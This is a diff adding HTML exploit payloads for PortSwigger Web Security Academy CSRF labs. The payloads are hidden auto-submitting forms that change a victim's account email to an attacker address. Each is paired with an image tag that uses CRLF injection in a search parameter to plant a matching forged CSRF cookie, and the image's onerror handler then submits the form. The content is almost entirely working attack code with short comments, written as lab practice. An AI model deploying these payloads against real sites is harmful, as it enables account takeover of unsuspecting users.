@@ -30,3 +30,20 @@
 <!-- img tag makes a reqeust to the search endpoint and adds our csrfkey cookie in user browser -->
 <!-- This will cause error as the image won't load: on error we submit the above form with js  -->
 <img src="https://0a08007f04f2107b83b53c9a00640086.web-security-academy.net/?search=test%0d%0aSet-Cookie:%20csrfKey=hcowLQxvaYIdMIlGcuJ78fSpbQNJ6fEk%3b%20SameSite=None" onerror="document.forms[0].submit()">
+
+
+
+
+<!--CSRF where token is duplicated in cookie  -->
+
+
+<form method="POST" action="https://0a2b0074047faf6f8269301b00fe00c7.web-security-academy.net/my-account/change-email">
+    <!-- Two hidden input to update the user email to our email -->
+  <input type="hidden" name="email" value="useris@pwned.net">
+  <input type="hidden" name="csrf" value="fake">
+</form>
+
+<!-- img tag makes a reqeust to the search endpoint and adds our csrfkey cookie in user browser -->
+<!-- This will cause error as the image won't load: on error we submit the above form with js  -->
+<img src="https://0a2b0074047faf6f8269301b00fe00c7.web-security-academy.net/?search=test%0d%0aSet-Cookie:%20csrf=fake%3b%20SameSite=None" onerror="document.forms[0].submit()">
+
